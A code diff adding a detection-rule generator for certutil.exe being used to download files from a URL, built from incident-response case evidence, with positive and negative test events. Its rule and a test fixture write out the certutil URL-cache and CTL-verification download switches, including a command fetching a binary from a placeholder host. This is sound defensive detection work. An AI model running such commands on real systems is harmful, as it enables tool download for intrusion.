@@ -201,10 +201,49 @@ def _wmi_spawn_candidate(case_id: str, mapping: Any, evidence: list[Any], incide
     return {"rule": rule, "tests": tests, "behaviour": "process_lineage", "indicator": False, "evidence": [ev], "victim_values": victim}, None
 
 
+def _certutil_download_candidate(case_id: str, mapping: Any, evidence: list[Any], incident_obs: list[Any],
+                                 events: tuple[Any, ...] = ()) -> tuple[Optional[dict[str, Any]], Any]:
+    """certutil asked to fetch a URL (its URL-cache or CTL verification switch). The URL itself stays out of the rule."""
+    keys = set(mapping.evidence_keys)
+    ev = next((e for e in events if e.event_key in keys and str(e.process_name or "").lower() == "certutil.exe" and e.command_line), None)
+    if ev is None:
+        return None, "NO_TEMPLATE"
+    rule = _rule(
+        case_id, mapping,
+        title="Certutil Fetching a File from a URL",
+        description="Candidate from case evidence: certutil.exe was given its URL-cache or CTL-verification switch together with "
+                    "a URL, a known way to download tools with a signed system binary. Requires analyst review.",
+        logsource={"category": "process_creation", "product": "windows"},
+        detection={
+            "selection_image": {"Image|endswith": "\\certutil.exe"},
+            "selection_switch": {"CommandLine|contains": ["urlcache", "verifyctl"]},
+            "selection_url": {"CommandLine|contains": ["http://", "https://"]},
+            "condition": "selection_image and selection_switch and selection_url",
+        },
+        falsepositives=["Administrators testing certificate revocation or CRL download with certutil",
+                        "A renamed copy of certutil is not matched (the rule reads the image name)"],
+    )
+    tests = [
+        {"name": "Observed in this case (command line from the record)", "kind": "positive", "from_evidence": True,
+         "event": {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": str(ev.command_line)}},
+        {"name": "The CTL-verification switch with an HTTPS address", "kind": "positive", "from_evidence": False,
+         "event": {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -verifyctl -f -split https://files.example.net/tool.bin"}},
+        {"name": "Clearing the URL cache, no address", "kind": "negative", "from_evidence": False,
+         "event": {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache * delete"}},
+        {"name": "Ordinary certificate dump", "kind": "negative", "from_evidence": False,
+         "event": {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -dump C:\\certs\\server.cer"}},
+        {"name": "Another program downloading", "kind": "negative", "from_evidence": False,
+         "event": {"Image": "C:\\Program Files\\Vendor\\updater.exe", "CommandLine": "updater.exe --urlcache https://updates.example.com/x"}},
+    ]
+    victim = [str(ev.host or "").lower(), str(ev.user or "").lower(), str(ev.command_line or "").lower()]
+    return {"rule": rule, "tests": tests, "behaviour": "signed_binary_download", "indicator": False, "evidence": [ev], "victim_values": victim}, None
+
+
 _TEMPLATES = {
     "MAP-T1547.001-REGISTRY-RUN-KEY": _registry_candidate,
     "MAP-T1566.002-LINK-THEN-DNS": _domain_candidate,
     "EP-T1047-WMI-PROVIDER-SPAWN": _wmi_spawn_candidate,
+    "EP-T1105-CERTUTIL-DOWNLOAD": _certutil_download_candidate,
 }
 
 
